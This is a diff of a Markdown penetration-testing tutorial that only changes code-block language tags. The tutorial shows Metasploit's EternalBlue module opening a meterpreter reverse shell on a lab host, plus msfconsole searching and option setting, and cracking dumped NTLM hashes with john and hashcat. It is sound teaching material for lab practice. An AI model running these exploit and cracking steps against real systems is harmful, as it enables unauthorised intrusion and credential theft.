@@ -24,7 +24,7 @@ When having completed an `nmap` scan, we find a detailed version number:
 
 Just searching for ["Windows 7 Professional 7601 Service Pack 1 **exploit**"](https://www.google.com/search?q=windows+7+professional+7601+service+pack+1+exploit) quickly finds us the MS17-010 "Eternal Blue" exploit at [rapid7.com](https://www.rapid7.com/db/modules/exploit/windows/smb/ms17_010_eternalblue/). Here we find the module called `exploit/windows/smb/ms17_010_eternalblue` that will run this exploit on a target. We'll start up `msfconsole` and see how we use the module:
 
-<pre class="language-shell"><code class="lang-shell"><strong>msf6 > use exploit/windows/smb/ms17_010_eternalblue
+<pre class="language-shell"><code class="lang-shellscript"><strong>msf6 > use exploit/windows/smb/ms17_010_eternalblue
 </strong>[*] No payload configured, defaulting to windows/x64/meterpreter/reverse_tcp
 <strong>msf6 exploit(windows/smb/ms17_010_eternalblue) > show options
 </strong>
@@ -69,7 +69,7 @@ LHOST => 10.8.47.141
 
 Afterward, we `run` it which will start a **listener** on port 4444 and accept connections on the specified IP address. Then the exploit itself will be **checked** on the target to test if it is vulnerable, and finally, it performs the Remote Code Execution exploit to trigger the reverse shell payload. After some time (and possibly failed attempts) we see it succeed with a newly created session:
 
-<pre class="language-sh"><code class="lang-sh"><strong>msf6 exploit(windows/smb/ms17_010_eternalblue) > run
+<pre class="language-sh"><code class="lang-shellscript"><strong>msf6 exploit(windows/smb/ms17_010_eternalblue) > run
 </strong>
 [*] Started reverse TCP handler on 10.8.46.141:4444
 [*] 10.10.212.158:445 - Using auxiliary/scanner/smb/smb_ms17_010 as check
@@ -104,7 +104,7 @@ One simple way of finding exploits is simply through a search engine. Looking up
 
 If you rather like staying on the command-line, the `msfconsole` has a `search` command where you can put keywords that will match any exploits in the local database. If you wanted to find the famous "Eternal Blue" exploit, for example, try searching for `search eternal blue` and find a few related exploits:
 
-<pre class="language-sh"><code class="lang-sh"><strong>msf6 > search eternal blue
+<pre class="language-sh"><code class="lang-shellscript"><strong>msf6 > search eternal blue
 </strong>
    #  Name                                      Disclosure Date  Rank     Check  Description
    -  ----                                      ---------------  ----     -----  -----------
@@ -135,7 +135,7 @@ When you have found the modules you want to run, be it an `exploit` or `auxiliar
 1. Start by **selecting** it with `use` with its ID from the `search`, or the full name. You can only use one module at a time. While typing this command tab-completion is available, and you can always go back after selecting a module using `back`
 2.  Configure the **options** of the module as seen in `show options` or `info`. There are some general options like `RHOST` and `RPORT` that every module has as the remote target, together with some more specific options depending on the module. These can all be set using `set`:<br>
 
-    <pre class="language-sh"><code class="lang-sh">> set [key] [value]
+    <pre class="language-sh"><code class="lang-shellscript">> set [key] [value]
     <strong>> set RHOST 10.10.10.10
     </strong>RHOST => 10.10.10.10
     </code></pre>
@@ -191,14 +191,14 @@ There is also the `run post/windows/gather/smart_hashdump` module that does the 
 
 When you have a list of hashes, you can crack them with either `john` (CPU) or `hashcat` (GPU). The latter takes longer to set up but is often much faster in cracking speed. The hashes are Windows NTLM hashes that can often be brute-forced at speeds of `~35GH/s` (that is 35 billion per second). Here are some practical examples:
 
-<pre class="language-shell-session" data-title="Using john"><code class="lang-shell-session"><strong>$ john hashes.txt --wordlist=/list/rockyou.txt --format=NT
+<pre class="language-shellscript" data-title="Using john"><code class="lang-shellscript"><strong>$ john hashes.txt --wordlist=/list/rockyou.txt --format=NT
 </strong>Loaded 2 password hashes with no different salts (NT [MD4 256/256 AVX2 8x3])
 <strong>P4ssw0rd         (User)
 </strong>... <a data-footnote-ref href="#user-content-fn-1">1.298g/s</a> ...
 Use the "--show --format=NT" options to display all of the cracked passwords reliably
 </code></pre>
 
-<pre class="language-shell-session" data-title="Using hashcat"><code class="lang-shell-session">$ hashcat -m 1000 hashes.txt /list/rockyou.txt --username
+<pre class="language-shellscript" data-title="Using hashcat"><code class="lang-shellscript">$ hashcat -m 1000 hashes.txt /list/rockyou.txt --username
 ...
 <strong>ac1dbef8523bafece1428e067c1b114f:P4ssw0rd
 </strong>... <a data-footnote-ref href="#user-content-fn-2">9GH/s</a> ...
